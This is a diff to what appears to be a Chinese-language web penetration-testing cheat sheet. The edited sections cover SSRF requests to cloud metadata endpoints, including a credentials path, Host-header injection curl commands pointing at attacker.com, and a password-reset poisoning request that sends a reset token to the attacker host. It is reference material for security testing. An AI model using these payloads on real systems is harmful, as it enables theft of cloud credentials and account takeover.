@@ -173,8 +173,8 @@ http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/def
 http://169.254.169.254/metadata/instance?api-version=2021-02-01
 
 # 阿里云
-http://100.100.100.200/latest/meta-data/
-http://100.100.100.200/latest/meta-data/ram/security-credentials/
+http://198.51.100.200/latest/meta-data/
+http://198.51.100.200/latest/meta-data/ram/security-credentials/
 
 # 腾讯云
 http://metadata.tencentyun.com/latest/meta-data/
@@ -224,7 +224,7 @@ curl -H "Host: target.com" -H "X-Forwarded-Host: attacker.com" https://target/lo
 curl -H "Host: target.com" -H "Host: attacker.com" https://target/login -i
 
 # 4. Host + 端口
-curl -H "Host: target.com:<EMAIL-REDACTED>" https://target/login -i
+curl -H "Host: target.com:8080@attacker.com" https://target/login -i
 ```
 
 **关注**：
@@ -355,7 +355,7 @@ POST /api/forgot-password HTTP/1.1
 Host: attacker.com
 Content-Type: application/json
 
-{"email":"<EMAIL-REDACTED>"}
+{"email":"hunter@example.com"}
 
 → 邮件链接：
 https://attacker.com/reset?token=eyJhb...
